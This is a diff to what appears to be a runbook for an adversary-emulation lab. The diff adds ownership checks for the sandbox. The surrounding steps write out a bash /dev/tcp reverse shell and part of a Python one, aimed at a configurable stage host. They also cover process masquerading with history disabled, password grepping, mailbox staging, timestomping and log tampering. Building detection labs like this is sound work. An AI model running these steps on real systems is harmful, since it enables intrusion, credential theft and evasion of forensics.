@@ -45,6 +45,7 @@ the MTTD budget. tenant-verified is 0 until this runs against a live tenant.
 
 ```bash
 L=/tmp/cortexsim-mp-024
+rm -rf "$L" && mkdir -m 700 "$L" || { echo "sandbox $L could not be created fresh: something else is at that path" >&2; exit 1; }
 mkdir -p "$L/usr/lib/php" "$L/etc/php/8.1/fpm" "$L/etc/php/8.1/cli" "$L/opt/plesk/php/8.2/etc"
 for d in "$L/etc/php/8.1/fpm" "$L/etc/php/8.1/cli" "$L/opt/plesk/php/8.2/etc"; do printf 'memory_limit = 128M\nauto_prepend_file =\n' > "$d/php.ini"; done
 printf '<?php /* cortexsim mp-024 inert stand-in: no eval, reads no input */ ?>\n' > "$L/usr/lib/php/plesk_sys_driver.php"
@@ -63,6 +64,7 @@ grep -rn auto_prepend_file "$L/etc/php" "$L/opt/plesk/php"
 
 ```bash
 L=/tmp/cortexsim-mp-024
+[ "$(stat -c %F:%u:%a "$L" 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox $L is missing or not ours: step-01 did not complete" >&2; exit 1; }
 H="$L/home/www-data"
 mkdir -p "$H"
 printf '# ~/.bashrc\nalias ll="ls -l"\nexport DB_PASSWORD=cortexsim-lab-not-a-secret\n' > "$H/.bashrc"
@@ -86,6 +88,7 @@ grep -iE 'pass(word)?' "$H/.bash_history" > /dev/null
 
 ```bash
 L=/tmp/cortexsim-mp-024
+[ "$(stat -c %F:%u:%a "$L" 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox $L is missing or not ours: step-01 did not complete" >&2; exit 1; }
 mkdir -p "$L/usr/local/bin" "$L/etc/systemd/system" "$L/var/spool/cron"
 cp /bin/sleep "$L/usr/local/bin/sys-control-client"
 cp /bin/sleep "$L/usr/local/bin/pip2.7"
@@ -106,6 +109,7 @@ wait
 
 ```bash
 L=/tmp/cortexsim-mp-024
+[ "$(stat -c %F:%u:%a "$L" 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox $L is missing or not ours: step-01 did not complete" >&2; exit 1; }
 SH="${STAGE_HOST:-127.0.0.1}"
 SP="${STAGE_PORT:-4444}"
 timeout 3 bash -c "bash -i >& /dev/tcp/$SH/$SP 0>&1" 2>/dev/null
@@ -126,7 +130,7 @@ timeout 3 python3 -c "import socket,subprocess,os;s=socket.socket();s.settimeout
 
 ```bash
 G=/dev/shm/.gs-cortexsim-mp024
-mkdir -p "$G"
+rm -rf "$G" && mkdir -m 700 "$G" || { echo "sandbox $G could not be created fresh: something else is at that path" >&2; exit 1; }
 cp /bin/sleep "$G/gs-dbus"
 GSOCKET_ARGS="-s cortexsim-lab-only" HISTFILE=/dev/null bash -c "exec -a '[kcached]' $G/gs-dbus 3" &
 sleep 1
@@ -238,6 +242,7 @@ python3 -m scripts.eal_simulator.cli run /tmp/mp-024-sysgorat-c2.yml --live
 
 ```bash
 L=/tmp/cortexsim-mp-024
+[ "$(stat -c %F:%u:%a "$L" 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox $L is missing or not ours: step-01 did not complete" >&2; exit 1; }
 M="$L/var/qmail/mailnames/gov-lab.example"
 for u in press.office minister.desk; do mkdir -p "$M/$u/Maildir/cur"; for i in 1 2 3; do printf 'From: notifications@social.example\nTo: %s@gov-lab.example\nSubject: Your account login code %s\n\nsynthetic cortexsim message\n' "$u" "$i" > "$M/$u/Maildir/cur/170000000$i.cortexsim:2,S"; done; done
 find "$L/var/qmail/mailnames" -path '*/Maildir/cur/*' -type f > "$L/maildir-index.txt"
@@ -296,6 +301,7 @@ python3 -m scripts.eal_simulator.cli run /tmp/mp-024-mail-upload.yml --live
 
 ```bash
 L=/tmp/cortexsim-mp-024
+[ "$(stat -c %F:%u:%a "$L" 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox $L is missing or not ours: step-01 did not complete" >&2; exit 1; }
 H="$L/home/www-data"
 mkdir -p "$L/var/log/nginx" "$H" "$L/tmp-stage"
 for f in auth.log syslog mail.log nginx/access.log; do printf 'cortexsim lab log line from %s\n' "${STAGE_HOST:-127.0.0.1}" > "$L/var/log/$f"; done
@@ -321,6 +327,7 @@ touch -t 202001010000 "$L/usr/lib/php/plesk_sys_driver.php"
 
 ```bash
 L=/tmp/cortexsim-mp-024
+[ "$(stat -c %F:%u:%a "$L" 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox $L is missing or not ours: step-01 did not complete" >&2; exit 1; }
 SH="${STAGE_HOST:-127.0.0.1}"
 grep -rl "$SH" "$L/var/log" > "$L/verify.out"
 test ! -s "$L/verify.out"
